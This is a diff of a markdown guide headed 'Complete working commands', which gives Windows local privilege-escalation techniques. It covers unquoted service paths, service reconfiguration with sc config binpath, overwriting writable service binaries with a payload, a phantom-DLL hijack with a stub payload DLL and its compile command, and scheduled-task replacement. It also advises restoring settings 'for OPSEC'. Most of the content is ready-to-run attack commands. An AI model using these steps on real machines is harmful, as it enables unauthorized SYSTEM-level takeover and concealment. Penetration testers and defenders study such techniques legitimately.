@@ -46,6 +46,7 @@ that prepends a world-writable folder to `%PATH%` lets any standard user satisfy
 ## Complete working commands
 
 ### Unquoted service path
+
 ```cmd
 :: Find unquoted auto-start services outside C:\Windows
 wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\" | findstr /i /v """
@@ -58,6 +59,7 @@ sc stop VulnSvc & sc start VulnSvc        :: or reboot if Start=auto
 ```
 
 ### Weak service ACL / config
+
 ```cmd
 :: accesschk: services writable by a low-priv group
 accesschk.exe /accepteula -uwcqv "Authenticated Users" *
@@ -69,6 +71,7 @@ sc config VulnSvc binpath= "<original path>"     :: restore for OPSEC
 ```
 
 ### Writable service binary
+
 ```cmd
 icacls "C:\Program Files\Service\binary.exe"     :: look for (M)/(F)/(W) for your group
 copy /y payload.exe "C:\Program Files\Service\binary.exe"
@@ -76,6 +79,7 @@ sc stop VulnSvc & sc start VulnSvc
 ```
 
 ### DLL / phantom DLL hijack
+
 ```text
 1) Identify the missing/hijackable DLL with Process Monitor:
    Filter: Result is "NAME NOT FOUND"  AND  Path ends with ".dll"  AND  Process = <priv proc>
@@ -83,6 +87,7 @@ sc stop VulnSvc & sc start VulnSvc
 3) Build a proxy DLL so the host app keeps working (see scripts/service_hijack_audit.ps1 -GenDll),
    then drop it and trigger the service/scheduled task.
 ```
+
 Minimal payload DLL (compile `x86_64-w64-mingw32-gcc -shared -o hostfxr.dll evil.c`):
 ```c
 #include <windows.h>
@@ -95,6 +100,7 @@ BOOL WINAPI DllMain(HINSTANCE h, DWORD reason, LPVOID r){
 ```
 
 ### Scheduled task abuse
+
 ```cmd
 schtasks /query /fo LIST /v | findstr /i "TaskName \"Run As User\" \"Task To Run\""
 :: If a SYSTEM task runs a writable binary/script -> replace it and wait for the trigger
